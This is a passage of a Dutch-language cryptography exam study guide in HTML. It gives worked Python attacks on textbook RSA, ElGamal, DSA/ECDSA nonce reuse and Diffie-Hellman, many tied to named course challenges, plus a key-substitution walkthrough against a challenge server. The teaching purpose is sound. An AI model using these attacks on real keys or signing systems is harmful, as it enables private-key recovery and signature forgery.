+<ul>
+<li><b>CMAC</b> (cipher-based MAC): gebruikt AES in CBC-stijl; het laatste blok wordt XOR'd met een afgeleide subsleutel K1 (volledig blok) of K2 (als het laatste blok padding nodig heeft). <i>Waarom twee subsleutels:</i> om een geldige MAC van een bericht niet te kunnen hergebruiken voor een bericht met toegevoegde nullen (lengte-ambiguïteit).</li>
+<li><b>Authenticated Encryption</b> combineert vertrouwelijkheid + integriteit in één:
+<ul><li><b>CCM</b> = CTR-encryptie + CBC-MAC (dit is wat WPA2/CCMP gebruikt, zie T8).</li>
+<li><b>GCM</b> = CTR-encryptie + GHASH (vermenigvuldiging in GF(2^128)) als MAC. Snel, maar <b>nonce-hergebruik is fataal</b>: twee berichten met dezelfde nonce laten de auth-subsleutel H oplossen → tags vervalsen (forbidden attack).</li></ul></li>
+<li><b>Waarom AE:</b> encryptie alleen (bijv. CTR) heeft geen integriteit → bit-flipping (T1/T2). AE voorkomt dat met een tag die de ciphertext dekt.</li>
+</ul>
+<p class="tag">In een opgave: zie je "GCM" + een herhaalde nonce → forbidden attack. Zie je CTR/CBC zonder MAC → malleability/padding-oracle (T2).</p></div>
+</section>
+<!-- ===== TOPIC 5 RSA ===== -->
+<section class="topic" id="t5" data-title="5· RSA">
+<h2>5 · Asymmetrische encryptie + RSA</h2>
+<p class="slideref">📑 <b>Slides:</b> deck <b>04 — AsymmetricEncryption</b> (RSA) + deck <b>04-Homework-Number-Theory</b> voor modulaire wiskunde en factoring.</p>
+
+<div class="card"><h3>⭐ ELKE RSA-variabele (lees eerst)</h3>
+<div class="vars"><table>
+<tr><th>Sym</th><th>Naam</th><th>Betekenis</th><th>Hoe eraan te komen</th></tr>
+<tr><td><code>p,q</code></td><td>priemfactoren</td><td>geheime priemen</td><td>meist onbekend → <b>factoriseer n</b></td></tr>
+<tr><td><code>n</code></td><td>modulus</td><td><code>n=p·q</code></td><td>publiek, gegeven</td></tr>
+<tr><td><code>e</code></td><td>publieke exponent</td><td>3/17/65537, of enorm</td><td>publiek, gegeven</td></tr>
+<tr><td><code>φ(n)</code></td><td>totient</td><td><code>(p−1)(q−1)</code></td><td>na factorisatie; nodig voor d</td></tr>
+<tr><td><code>d</code></td><td>privé-exponent</td><td><code>e·d≡1 mod φ</code></td><td><code>d=pow(e,-1,φ)</code></td></tr>
+<tr><td><code>m</code></td><td>message</td><td>plaintext als getal</td><td><b>wat je zoekt</b>; <code>m=bytes_to_long(FLAG)</code></td></tr>
+<tr><td><code>c</code></td><td>ciphertext</td><td><code>c=m^e mod n</code></td><td>gegeven</td></tr>
+</table></div>
+<p><b>Standaardroute met p,q:</b> <code>phi=(p-1)*(q-1); d=pow(e,-1,phi); m=pow(c,d,n); print(l2b(m))</code>. Alle variaties draaien om "hoe kom ik aan p,q of rechtstreeks aan m".</p>
+<p class="tag"><b>Eerste reflex bij elke RSA-opgave:</b> (1) check factordb.com of n al bekend is; (2) kijk naar de grootte van e; (3) loop de signalen hieronder af. <b>RsaCtfTool</b> automatiseert bijna alles: <code>python3 RsaCtfTool.py --publickey key.pem --uncipherfile ct.bin</code>.</p></div>
+
+<div class="card"><h3>Variatie 1 — Kleine e, kleine m (cube root)</h3>
+<p class="rec">Herken: <code>e=3</code> (of klein), <code>c</code> veel korter dan <code>n</code> → <code>m^e &lt; n</code>, geen mod-wrap.</p>
+<pre><code>m = iroot(c, e); assert m**e == c; print(l2b(m))
+# m^e nét groter dan n (een paar keer gewrapt):
+for k in range(100000):
+    m = iroot(c + k*n, e)
+    if m**e == c + k*n: print(l2b(m)); break</code></pre>
+<div class="ex"><b>Mini:</b> e=3, c=8 ⇒ m=iroot(8,3)=2. Als m^3 wrapt: probeer c+k·n.</div></div>
+
+<div class="card"><h3>Variatie 2 — Håstad broadcast <span class="pill solved">The group chat</span></h3>
+<p class="rec">Herken: zelfde m, kleine e, naar ≥e ontvangers met <b>verschillende n</b>.</p>
+<div class="vars">CRT over (c_i, n_i) geeft <code>x=m^e mod ∏n_i</code>; omdat <code>m^e&lt;∏n_i</code> is <code>x=m^e</code> exact → e-de wortel.</div>
+<pre><code>x = crt([c1,c2,c3], [n1,n2,n3]); m = iroot(x, 3); assert m**3==x; print(l2b(m))</code></pre>
+<p class="tag">Twee n niet copriem? <code>gcd(ni,nj)</code> geeft meteen een gedeelde priem → variatie 6. (= "the better group chat".)</p></div>
+
+<div class="card"><h3>Variatie 3 — Common modulus <span class="pill solved">Free keys</span></h3>
+<p class="rec">Herken: één <code>n</code>, twee copriemе <code>e1,e2</code>, zelfde m, twee c.</p>
+<div class="vars">Bézout: <code>a·e1+b·e2=1</code> ⇒ <code>c1^a·c2^b = m mod n</code>.</div>
+<pre><code>g,a,b = egcd(e1,e2); assert g==1
+pw=lambda c,x: pow(c,x,n) if x&gt;=0 else pow(inv(c,n),-x,n)
+m = pw(c1,a)*pw(c2,b)%n; print(l2b(m))</code></pre></div>
+
+<div class="card"><h3>Variatie 4 — Wiener (kleine d / enorme e) <span class="pill solved">Sports car</span></h3>
+<p class="rec">Herken: <code>e</code> bijna zo groot als <code>n</code> ("snelle decryptie"). Werkt voor <code>d&lt;n^(1/4)/3</code>.</p>
+<pre><code>def cf(a,b):
+    q=[]
+    while b: q.append(a//b); a,b=b,a%b
+    return q
+def convs(q):
+    h0,h1,k0,k1=0,1,1,0
+    for a in q: h0,h1=h1,a*h1+h0; k0,k1=k1,a*k1+k0; yield h1,k1
+for k,d in convs(cf(e,n)):
+    if k==0 or (e*d-1)%k: continue
+    phi=(e*d-1)//k; s=n-phi+1; disc=s*s-4*n
+    if disc&gt;=0 and isqrt(disc)**2==disc: print("d=",d); print(l2b(pow(c,d,n))); break</code></pre>
+<p class="tag">e groot maar Wiener faalt? Boneh-Durfee (tot d&lt;n^0.292) in Sage, of <code>owiener</code>/RsaCtfTool.</p></div>
+
+<div class="card"><h3>Variatie 5 — n factoriseren <span class="pill solved">Sifting sand</span></h3>
+<table><tr><th>Situatie</th><th>Methode</th></tr>
+<tr><td>n ≤ ~110 bit</td><td><code>sympy.factorint</code>, Pollard rho, yafu/msieve/cado-nfs</td></tr>
+<tr><td>p≈q</td><td><b>Fermat</b> (zie HTTP"S"-walkthrough)</td></tr>
+<tr><td>p−1 smooth</td><td>Pollard p−1</td></tr>
+<tr><td>meerdere n delen een priem</td><td><code>gcd(ni,nj)</code></td></tr>
+<tr><td>n in factordb</td><td>factordb.com</td></tr></table>
+<pre><code>from sympy import factorint
+p,q = list(factorint(n))                  # kleine n
+def rho(n,c=1):
+    x=y=2;d=1
+    while d==1:
+        x=(x*x+c)%n; y=(y*y+c)%n; y=(y*y+c)%n; d=gcd(abs(x-y),n)
+    return d if d!=n else rho(n,c+1)
+def fermat(n):
+    a=isqrt(n)+1
+    while True:
+        b2=a*a-n; b=isqrt(b2)
+        if b*b==b2: return a-b,a+b
+        a+=1
+def pm1(n,B=10**6):
+    a=2
+    for j in range(2,B):
+        a=pow(a,j,n); d=gcd(a-1,n)
+        if 1&lt;d&lt;n: return d
+# hele boodschap in blokken (Sifting sand):
+out=b"".join(pow(ci,d,n).to_bytes(blok,"big") for ci in cts)[:orig_len]</code></pre></div>
+
+<div class="card"><h3>Variatie 6 — Gedeelde priem tussen twee moduli, volledig uitgewerkt</h3>
+<p class="rec">Herken: je krijgt <b>meerdere</b> RSA-moduli (<code>n1, n2, …</code>), bijvoorbeeld meerdere gebruikers/berichten. Geen enkele n is op zich factoriseerbaar.</p>
+<ol class="steps">
+<li><b>Waarom het werkt:</b> als twee moduli per ongeluk dezelfde priem delen (<code>n1 = p·q1</code>, <code>n2 = p·q2</code>), dan is <code>gcd(n1,n2) = p</code> — en een gcd van twee enorme getallen reken je in milliseconden, terwijl één n factoriseren onmogelijk is. Slechte sleutelgeneratie (zwakke randomness) veroorzaakt dit.</li>
+<li><b>Bereken de gcd over alle paren.</b> Vind twee moduli met <code>gcd &gt; 1</code>. Dat gemeenschappelijke deel is <code>p</code>.</li>
+<li><b>Haal de rest.</b> <code>q = n // p</code>, dan <code>φ = (p-1)(q-1)</code>, <code>d = inverse(e, φ)</code>, <code>m = pow(c, d, n)</code>.</li>
+</ol>
+<pre><code>from math import gcd
+from Crypto.Util.number import inverse, long_to_bytes
+for i in range(len(ns)):
+    for j in range(i+1, len(ns)):
+        p = gcd(ns[i], ns[j])
+        if p != 1:                                   # gevonden!
+            n = ns[i]; q = n//p
+            d = inverse(e, (p-1)*(q-1))
+            print(long_to_bytes(pow(cs[i], d, n)))</code></pre>
+<p><b>Resultaat:</b> volledige factorisatie → privésleutel → flag, puur offline.</p></div>
+
+<div class="card"><h3>Variatie 6b — φ(n) of d bekend → n factoriseren, volledig uitgewerkt</h3>
+<p class="rec">Herken: de opgave geeft je naast n,e ook <b>φ(n)</b> rechtstreeks, óf de privésleutel <b>d</b> (maar niet p,q), en vraagt iets waarvoor je toch p,q nodig hebt.</p>
+<ol class="steps">
+<li><b>Als φ bekend is:</b> gebruik <code>p+q = n − φ + 1</code> (want <code>φ = (p-1)(q-1) = n − p − q + 1</code>) en <code>p·q = n</code>. p en q zijn dan de wortels van <code>x² − (p+q)·x + n = 0</code> → de abc-formule. <i>Waarom:</i> twee vergelijkingen, twee onbekenden.</li>
+<li><b>Als alleen d bekend is:</b> <code>k = e·d − 1</code> is een veelvoud van φ. Schrijf <code>k = 2^t · r</code> (r oneven). Kies een willekeurige <code>g</code>, bereken <code>x = pow(g, r, n)</code> en kwadrateer herhaald; op het moment dat <code>x ≠ ±1</code> maar <code>x² ≡ 1</code>, geeft <code>gcd(x−1, n)</code> een factor p. Herhaal met andere g tot het lukt (standaard "d→factor"-algoritme).</li>
+</ol>
+<pre><code># phi bekend:
+from math import isqrt
+s = n - phi + 1                      # = p+q
+d2 = isqrt(s*s - 4*n)                # sqrt((p-q)^2)
+p, q = (s+d2)//2, (s-d2)//2
+# d bekend -&gt; factor:
+import random
+def factor_from_d(n,e,d):
+    k=e*d-1; t=0; r=k
+    while r%2==0: r//=2; t+=1
+    while True:
+        g=random.randrange(2,n-1); x=pow(g,r,n)
+        for _ in range(t):
+            y=pow(x,2,n)
+            if y==1 and x!=1 and x!=n-1:
+                from math import gcd; return gcd(x-1,n)
+            x=y</code></pre>
+<p><b>Resultaat:</b> p en q → je kunt elk bericht ontsleutelen of de sleutel verifiëren.</p></div>
+
+<div class="card"><h3>Variatie 6c — Malleability / textbook-RSA chosen-ciphertext, volledig uitgewerkt</h3>
+<p class="rec">Herken: er is een decryptie-orakel dat <b>elke</b> ciphertext ontsleutelt <i>behalve</i> de doel-ciphertext <code>c</code> (die weigert hij), en er is geen padding (textbook RSA).</p>
+<ol class="steps">
+<li><b>Waarom het werkt:</b> textbook RSA is <i>multiplicatief</i>: <code>(m·t)^e ≡ c · t^e (mod n)</code>. Je kunt de plaintext dus "blind" met een factor t vermenigvuldigen, het gewijzigde ciphertext laten ontsleutelen, en achteraf door t delen.</li>
+<li><b>Maak een gemaskeerd ciphertext.</b> Kies <code>t=2</code>: <code>c' = c · pow(2, e, n) % n</code>. Dit is niet gelijk aan c, dus het orakel ontsleutelt het.</li>
+<li><b>Vraag het orakel</b> om <code>c'</code> te ontsleutelen. <b>Output:</b> <code>m' = 2·m mod n</code>.</li>
+<li><b>Herstel m.</b> <code>m = m' · inverse(2, n) % n</code> (of gewoon <code>m'//2</code> als er geen wrap-around was). Dan <code>long_to_bytes(m)</code>. <b>Output:</b> de flag.</li>
+</ol>
+<pre><code>c2 = c * pow(2, e, n) % n            # blind met factor 2
+m2 = oracle_decrypt(c2)               # orakel geeft 2*m mod n
+m  = m2 * inverse(2, n) % n
+print(long_to_bytes(m))</code></pre>
+<p><b>Resultaat:</b> de plaintext zonder de privésleutel, puur door de multiplicatieve structuur te misbruiken. Les: RSA zonder padding (OAEP) biedt geen integriteit.</p></div>
+
+<div class="card"><h3>Variatie 6d — Kleine plaintextruimte & signature-forgery, volledig uitgewerkt</h3>
+<ol class="steps">
+<li><b>Kleine plaintextruimte (brute-force).</b> Herken: de plaintext kan maar weinig waarden aannemen (een getal 0–9999, een datum, een ja/nee, een korte PIN). Omdat RSA deterministisch is zonder padding, versleutel je gewoon elke kandidaat en vergelijk: <code>for m in bereik: if pow(m,e,n)==c: gevonden</code>. <i>Waarom:</i> publieke sleutel = je kunt zelf versleutelen, dus je bouwt een woordenboek van ciphertexts.</li>
+<li><b>Existential signature-forgery.</b> Herken: textbook RSA-signature (<code>s = m^d</code>) zonder hash/padding. Door multiplicativiteit: als je legitieme handtekeningen <code>s1=m1^d</code> en <code>s2=m2^d</code> hebt, dan is <code>s1·s2 mod n</code> een geldige handtekening voor <code>m1·m2 mod n</code>. Zo vervals je een handtekening voor een bericht dat je nooit liet tekenen.</li>
+<li><b>n is een kwadraat (p=q).</b> Herken: <code>isqrt(n)**2 == n</code>. Dan is <code>p = isqrt(n)</code> en <code>φ = p·(p-1)</code> (niet <code>(p-1)²</code>!). Daarmee <code>d = inverse(e, φ)</code>.</li>
+</ol>
+<pre><code>from Crypto.Util.number import long_to_bytes, inverse
+for m in range(0, 100000):                 # kleine ruimte
+    if pow(m, e, n) == c: print(long_to_bytes(m)); break
+forged = (s1 * s2) % n                      # handtekening voor m1*m2
+from math import isqrt
+if isqrt(n)**2 == n: p=isqrt(n); d=inverse(e, p*(p-1))   # p==q</code></pre></div>
+
+<div class="card"><h3>Variatie 6e — Geavanceerd (Coppersmith, Franklin-Reiter, CRT-fault) — eerlijk over gereedschap</h3>
+<p class="rec">Deze werken, maar vragen <b>SageMath</b> (pip-installeerbaar, maar zwaar) of een specifieke setup. Herken ze en weet de aanpak; de bovenstaande aanvallen dekken de meeste examenvragen.</p>
+<ol class="steps">
+<li><b>Deel van m of p bekend (Coppersmith).</b> Ken je de meeste bits van de plaintext (stereotyped message: <code>cns{</code> + onbekend staartje) of de bovenste helft van p, dan vindt Coppersmith's <code>small_roots</code> in Sage de rest, mits het onbekende deel klein genoeg is (&lt; n^(1/e) voor de message-variant).</li>
+<li><b>Franklin-Reiter (verwante berichten).</b> Twee ciphertexts van <code>m</code> en <code>m+a</code> (bekende a), zelfde e,n → de gcd van de polynomen <code>x^e − c1</code> en <code>(x+a)^e − c2</code> over ℤ_n levert een lineaire factor <code>(x − m)</code>, dus m. Sage-berekening.</li>
+<li><b>CRT-RSA fault attack.</b> Een server die met CRT tekent en één keer een <i>foute</i> handtekening <code>s'</code> produceerde (hardware-fout): <code>gcd(s'^e − m, n) = p</code>. Eén foute signature lekt de volledige sleutel.</li>
+</ol>
+<pre><code># Sage (indien beschikbaar): pip install sagemath of de Sage-binary
+# Coppersmith stereotyped message:
+#   P.&lt;x&gt; = PolynomialRing(Zmod(n)); f = (known + x)^e - c; f.small_roots()
+# CRT-fault (pure Python):
+from math import gcd
+p = gcd(pow(s_fout, e, n) - m, n)          # = p, zodra één fout optrad</code></pre>
+<p class="w">Eerlijk: Coppersmith/Franklin-Reiter heb je zelden nodig en ze vragen Sage. Probeer eerst alle aanvallen hierboven (6–6d) en de hoofd-RSA-kaarten.</p></div>
+<div class="card"><h3>Reken-exercise — snelle modulaire exponentiatie (square-and-multiply)</h3>
+<p class="rec">Herken: "compute c = m^e mod n by hand / efficiently", of de slide over "efficient exponentiation". Python doet dit met <code>pow(m,e,n)</code>, maar de exam vraagt soms de methode.</p>
+<p>Verwerk de exponent bit per bit (van hoog naar laag): kwadrateer altijd, vermenigvuldig met de basis als het bit 1 is.</p>
+<pre><code>def modexp(base, exp, mod):
+    r = 1; base %= mod
+    for bit in bin(exp)[2:]:         # van MSB naar LSB
+        r = (r*r) % mod              # square
+        if bit == "1": r = (r*base) % mod   # multiply
+    return r
+# identiek aan pow(base,exp,mod)</code></pre></div>
+<div class="card"><h3>RSA — theorie-aanvallen uit de slides (timing, CCA, OAEP)</h3>
+<ul>
+<li><b>Mathematische aanval</b> = n factoriseren (de hoofdbedreiging); daarom moet <code>gcd(p-1,q-1)</code> klein zijn en p,q niet te dicht bij elkaar.</li>
+<li><b>Timing attack</b>: de tijd van <code>pow(c,d,n)</code> lekt bits van d (want "multiply" gebeurt alleen bij een 1-bit). <b>Tegenmaatregel: blinding</b> — vermenigvuldig c met <code>r^e</code> vóór decryptie en deel het resultaat door r, zodat de timing niet van de echte c afhangt.</li>
+<li><b>Chosen-ciphertext attack (CCA)</b>: textbook-RSA is multiplicatief (<code>c·2^e</code> decrypt naar 2m) → een aanvaller laat gerelateerde ciphertexts ontsleutelen. <b>Tegenmaatregel: OAEP</b>-padding (random + hashing) maakt RSA niet-malleable; zonder OAEP is textbook-RSA onveilig.</li>
+</ul>
+<p class="tag">In een opgave betekent "no padding"/"textbook RSA" bijna altijd dat een van deze malleability-trucs bedoeld is (zie ook T5 variatie 6).</p></div>
+</section>
+<!-- ===== TOPIC 6 ELGAMAL/SIG ===== -->
+<section class="topic" id="t6" data-title="6· ElGamal & handtekeningen">
+<h2>6 · ElGamal-encryptie + digitale handtekeningen</h2>
+<p class="slideref">📑 <b>Slides:</b> deck <b>04 — AsymmetricEncryption</b> (zoek "ElGamal", "Diffie-Hellman", DSA en discrete log).</p>
+
+<div class="card"><h3>⭐ ElGamal-variabelen</h3>
+<div class="vars"><table>
+<tr><th>Sym</th><th>Betekenis</th><th>Hoe</th></tr>
+<tr><td><code>p,g</code></td><td>priem modulus, generator</td><td>publiek</td></tr>
+<tr><td><code>x</code></td><td>privésleutel</td><td>discrete log van y, of via nonce-fout</td></tr>
+<tr><td><code>y=g^x</code></td><td>publieke sleutel</td><td>publiek</td></tr>
+<tr><td><code>k</code></td><td>per-bericht nonce</td><td>geheim; fout = breuk</td></tr>
+<tr><td><code>c1=g^k</code>, <code>c2=m·y^k</code></td><td>ciphertext-paar</td><td>gegeven</td></tr>
+<tr><td><code>s=y^k=c1^x</code></td><td>masker</td><td><code>m=c2·s^{-1}</code></td></tr>
+</table></div>
+<p><b>Decrypt met x:</b> <code>m = c2*pow(c1,-x,p)%p</code>; <code>FLAG=l2b(m)</code>.</p></div>
+
+<div class="card"><h3>Variatie 1 — Hergebruikte nonce (zelfde c1) <span class="pill solved">Asymmetric Nonsense</span></h3>
+<p class="rec">Herken: twee ciphertexten met <b>gelijke c1</b> ⇒ zelfde k ⇒ zelfde masker.</p>
+<pre><code># known plaintext m1 bij (c1,c2_1), flag bij (c1,c2_2):
+m2 = c2_2 * m1 * inv(c2_1, p) % p; print(l2b(m2))
+# zonder m1: m1/m2 = c2_1/c2_2 → gok crib en vergelijk</code></pre></div>
+
+<div class="card"><h3>Variatie 2 — Bekende plaintext + verwante nonce <span class="pill solved">Fresh Every Time</span></h3>
+<p class="rec">Herken: nonces "vers" maar één (m,c1,c2) gepubliceerd en/of nonces verwant (c1-verhouding klein / macht van g).</p>
+<ol class="steps">
+<li>Masker uit het bekende paar: <code>s_known=c2_known·m_known^{-1} = y^{k_known}</code>.</li>
+<li>Verband: <code>r=c1_flag·c1_known^{-1}=g^{k_flag−k_known}</code>; zoek t (klein) met <code>g^t==r</code> (brute/BSGS).</li>
+<li><code>s_flag=s_known·y^t</code>; <code>m=c2_flag·s_flag^{-1}</code>.</li>
+</ol>
+<pre><code>s_known=c2_known*inv(m_known,p)%p
+r=c1_flag*inv(c1_known,p)%p
+for t in range(-100000,100001):
+    if pow(g,t%(p-1),p)==r:
+        print(l2b(c2_flag*inv(s_known*pow(y,t,p)%p,p)%p)); break</code></pre>
+<p class="tag">Lukt niet → discrete-log (variatie 3): bereken x en decrypt gewoon.</p></div>
+
+<div class="card"><h3>Variatie 3 — Discrete log (x uit y, of k)</h3>
+<p class="rec">Herken: klein p, smooth p−1, of kleine exponent.</p>
+<ul><li>Klein p: <code>sympy.discrete_log(p,y,g)</code> (doet Pohlig-Hellman+BSGS intern).</li>
+<li>x/k klein (bv. 40-bit): BSGS (toolbox).</li></ul>
+<pre><code>x = bsgs(g, y, p, 1&lt;&lt;40); print(l2b(c2*pow(c1,-x,p)%p))
+# of: from sympy.ntheory.residue_ntheory import discrete_log; x=discrete_log(p,y,g)</code></pre></div>
+
+<div class="card"><h3>⭐ DSA-variabelen + formules</h3>
+<div class="vars"><table>
+<tr><th>Sym</th><th>Betekenis</th></tr>
+<tr><td><code>p,q</code></td><td>primes, q|(p−1), q = orde (160/256-bit)</td></tr>
+<tr><td><code>g</code></td><td>generator orde q</td></tr>
+<tr><td><code>x</code> / <code>y=g^x</code></td><td>privé signing / publieke verify</td></tr>
+<tr><td><code>k</code></td><td>per-handtekening nonce</td></tr>
+<tr><td><code>h=H(m)%q</code></td><td>hash van bericht</td></tr>
+<tr><td><code>r,s</code></td><td><code>r=(g^k%p)%q</code>, <code>s=k^{-1}(h+x·r)%q</code></td></tr>
+</table></div>
+<p><b>Verify:</b> <code>w=inv(s,q);u1=h·w%q;u2=r·w%q;v=(pow(g,u1,p)*pow(y,u2,p)%p)%q; v==r</code>.</p></div>
+
+<div class="card"><h3>Variatie 4 — DSA hergebruikte k (zelfde r) → privésleutel <span class="pill solved">Double Entry</span></h3>
+<p class="rec">Herken: twee handtekeningen met <b>dezelfde r</b> ⇒ zelfde k. "Flag encrypted with a key derived from the private signing key." (Zelfde logica als ECDSA nonce-reuse.)</p>
+<ol class="steps">
+<li><code>k=(h1−h2)·(s1−s2)^{-1} mod q</code>.</li>
+<li><code>x=(s1·k−h1)·r^{-1} mod q</code>; check <code>pow(g,x,p)==y</code>.</li>
+<li>Leid de symmetrische sleutel af zoals de opgave zegt en ontsleutel/XOR de flag.</li>
+</ol>
+<pre><code>H=lambda m:int(hashlib.sha256(m).hexdigest(),16)%q
+k=(H(m1)-H(m2))*inv(s1-s2,q)%q
+x=(s1*k-H(m1))*inv(r,q)%q; assert pow(g,x,p)==y
+key=hashlib.sha256(str(x).encode()).digest()   # of zoals opgave voorschrijft
+print(xor(ct, (key*(len(ct)//len(key)+1))[:len(ct)]))</code></pre></div>
+
+<div class="card"><h3>Variatie 5 — Andere nonce-/handtekeningfouten, elk volledig uitgewerkt</h3>
+<p class="rec">Alle DSA/ElGamal-handtekeningaanvallen draaien om de geheime nonce <code>k</code>. Zodra je k kent (of een relatie tussen twee k's), val de privésleutel <code>x</code> eruit. Hieronder per fout: waarom, de stappen, de formule.</p>
+
+<h4>1. k is bekend (of lekt direct)</h4>
+<ol class="steps">
+<li><b>Waarom:</b> een DSA-handtekening is <code>s = k⁻¹·(h + x·r) mod q</code>. Ken je k, dan is x de enige onbekende.</li>
+<li><b>Herschik naar x:</b> <code>x = (s·k − h) · r⁻¹ mod q</code>.</li>
+<li><b>Controleer:</b> <code>pow(g, x, p) == y</code> (de publieke sleutel). Klopt het, dan heb je x.</li>
+</ol>
+
+<h4>2. Lineaire relatie tussen twee nonces: k₂ = a·k₁ + b (a,b bekend)</h4>
+<ol class="steps">
+<li><b>Waarom:</b> twee handtekeningen geven twee vergelijkingen in de onbekenden k₁ en x. Met de bekende relatie tussen k₁ en k₂ elimineer je een onbekende.</li>
+<li><b>Opzet:</b> <code>s₁·k₁ = h₁ + x·r₁</code> en <code>s₂·(a·k₁+b) = h₂ + x·r₂</code> (alles mod q).</li>
+<li><b>Los k₁ op</b> door x te elimineren, vul in en bereken x. (Dit is de "gerelateerde nonce"-aanval; zie ook de uitgewerkte kaart "Fresh Every Time".)</li>
+</ol>
+
+<h4>3. Kleine / voorspelbare k (bijv. k &lt; 2³⁰, of uit een zwakke PRNG)</h4>
+<ol class="steps">
+<li><b>Waarom:</b> als de ruimte van k klein is, test je ze gewoon allemaal.</li>
+<li><b>Brute-force:</b> voor elke kandidaat-k check <code>pow(g, k, p) % q == r</code> (dat is hoe r is gevormd). Match → gebruik aanval 1 om x te vinden.</li>
+</ol>
+<pre><code>from Crypto.Util.number import inverse
+# aanval 1 (k bekend):
+x = (s*k - h) * inverse(r, q) % q
+assert pow(g, x, p) == y
+# aanval 3 (kleine k):
+for k in range(1, 2**24):
+    if pow(g, k, p) % q == r:
+        x = (s*k - h) * inverse(r, q) % q; break</code></pre>
+
+<h4>4. ElGamal-handtekening met hergebruikte k</h4>
+<ol class="steps">
+<li><b>Vorm:</b> <code>r = g^k mod p</code>, <code>s = (h − x·r)·k⁻¹ mod (p−1)</code>. Twee berichten met dezelfde k geven dezelfde r.</li>
+<li><b>Los k op:</b> <code>s₁ − s₂ = (h₁ − h₂)·k⁻¹ mod (p−1)</code> → <code>k = (h₁−h₂)·(s₁−s₂)⁻¹ mod (p−1)</code>. <i>Let op:</i> hier is de modulus <code>p−1</code> (niet priem), dus <code>gcd(s₁−s₂, p−1)</code> kan &gt;1 zijn → er zijn meerdere oplossingen; probeer ze allemaal.</li>
+<li><b>Dan x:</b> <code>x = (h₁ − s₁·k)·r⁻¹ mod (p−1)</code>, controleer met <code>pow(g,x,p)==y</code>.</li>
+</ol>
+
+<h4>5. ECDSA nonce-reuse</h4>
+<ol class="steps">
+<li><b>Exact dezelfde wiskunde als DSA</b> (zie de uitgewerkte kaart "Double Entry"), alleen leven r en de punten op een elliptische kromme in plaats van mod p. Twee handtekeningen met dezelfde r verraden dat k is hergebruikt.</li>
+<li><b>Bereken</b> <code>k = (h₁−h₂)·(s₁−s₂)⁻¹ mod n</code>, dan <code>x = (s₁·k − h₁)·r⁻¹ mod n</code> (n = orde van de kromme).</li>
+</ol>
+
+<h4>6. RSA-handtekening zonder hash/padding</h4>
+<p>Multiplicatief: <code>s(m₁)·s(m₂) = s(m₁·m₂) mod n</code> → existential forgery (zie RSA-variatie 6d). Of laat iemand een "blinded" waarde tekenen en reken terug (blinding).</p>
+
+<h4>7. Nonce-bias (slechts een paar bits van k bekend, over véél handtekeningen)</h4>
+<p class="w">Dit is het Hidden Number Problem, opgelost met een lattice-reductie (LLL) in Sage, en vraagt tientallen handtekeningen. Eerlijk: zelden nodig op dit examen en gereedschap-zwaar — herken het, maar reken op de aanvallen 1–5 hierboven.</p></div>
+<div class="card"><h3>RSA-PSS & RSA-signatures (uit de slides)</h3>
+<ul>
+<li><b>Textbook RSA-signature:</b> <code>s = pow(hash, d, n)</code>, verifieer met <code>pow(s,e,n)==hash</code>. Onveilig zonder padding (multiplicatief → existential forgery; zie T5/T6 variatie 5).</li>
+<li><b>RSA-PSS</b> (Probabilistic Signature Scheme): voegt een random salt + hashing (via een mask generating function MGF) toe vóór het tekenen, zodat handtekeningen gerandomiseerd en niet-vervalsbaar zijn. Verificatie herberekent de encoding en vergelijkt. Dit is het veilige, moderne RSA-signature-schema.</li>
+<li><b>In een opgave:</b> zie je "textbook"/"no padding" bij een signature → forgery mogelijk. Zie je "PSS" → geen simpele wiskundige forgery; de zwakte zit dan elders (hergebruikte sleutel, zwakke hash, enz.).</li>
+</ul></div>
+</section>
+
+<!-- ===== TOPIC 7 KEY DIST ===== -->
+<section class="topic" id="t7" data-title="7· Key distribution">
+<h2>7 · Key distribution</h2>
+<p class="slideref">📑 <b>Slides:</b> deck <b>05 — MutualTrust</b> (KDC, Needham-Schroeder, Kerberos, "Certificate Authority"/X.509).</p>
+
+<div class="card"><h3>Diffie-Hellman</h3>
+<div class="vars"><b>Variabelen:</b> publiek <code>p,g</code>. A: geheim <code>a</code>, stuurt <code>A=g^a</code>. B: geheim <code>b</code>, stuurt <code>B=g^b</code>. Gedeeld <code>K=B^a=A^b=g^{ab}</code>. Sleutel: <code>key=sha256(str(K).encode()).digest()</code> (kijk wat de opgave doet).</div>
+<ul>
+<li><b>Klein/standaard p of kleine exponent:</b> discrete log (BSGS/Pohlig-Hellman) → a of b → K. (Zie SSH-walkthrough: 32-bit exponent.)</li>
+<li><b>Kleine subgroep</b> (p−1 veel kleine factoren): Pohlig-Hellman lekt de exponent mod kleine factoren; of een element van kleine orde insturen ⇒ K in kleine set → brute.</li>
+<li><b>Logjam</b> (herbruikte 512-1024-bit standaard-p): precomputatie.</li>
+<li><b>MITM</b>: DH niet geauthenticeerd ⇒ Mallory wisselt met beide een eigen sleutel. Oplossing: signatures/certificaten (de reden voor TLS/IKE).</li>
+</ul>
+<pre><code>a = bsgs(g, A, p, 1&lt;&lt;40); K = pow(B, a, p)   # kleine exponent
+# of: sympy.discrete_log(p, A, g)</code></pre></div>
+
+<div class="card"><h3>Variatie — Open key-directory / key substitution <span class="pill net">Phone Book</span></h3>
+<p class="rec">Herken: publieke directory waar iedereen een key registreert, afzender versleutelt naar de opgevraagde naam, directory is <b>open</b>.</p>
+<p>Geen authenticatie van naam↔sleutel ⇒ laat de afzender versleutelen naar een key waarvan jij de privésleutel kent.</p>
+<ol class="steps">
+<li><code>GET /params</code> → p,g.</li>
+<li>Kies <code>x</code>, <code>y=pow(g,x,p)</code>, <code>POST /directory {"name":"mallory","y":y}</code>.</li>
+<li><code>GET /send?to=mallory</code> → (c1,c2).</li>
+<li><code>m=c2*pow(c1,-x,p)%p</code>; <code>secret=l2b(m)</code>.</li>
+</ol>
+<p class="tag">Variant: overschrijf Bob's entry; of registreer <code>y=1</code> (⇒ c2=m) of <code>y=g</code> voor een triviaal masker.</p></div>
+
+<div class="card"><h3>Needham-Schroeder (symmetrisch) + zwaktes</h3>
+<pre><code>1. A -&gt; S : A, B, Na
+2. S -&gt; A : {Na, B, Kab, {Kab, A}Kb}Ka
+3. A -&gt; B : {Kab, A}Kb
+4. B -&gt; A : {Nb}Kab
+5. A -&gt; B : {Nb-1}Kab</code></pre>
+<p><b>Denning-Sacco:</b> bericht 3 heeft geen tijdstempel ⇒ replay met een oude gecompromitteerde Kab. Nonces Na/Nb beschermen bericht 2/4. Asymmetrische variant: Lowe-MITM, verholpen door B's identiteit op te nemen.</p></div>
+
+<div class="card"><h3>Kerberos + PKI (theorie)</h3>
+<ul>
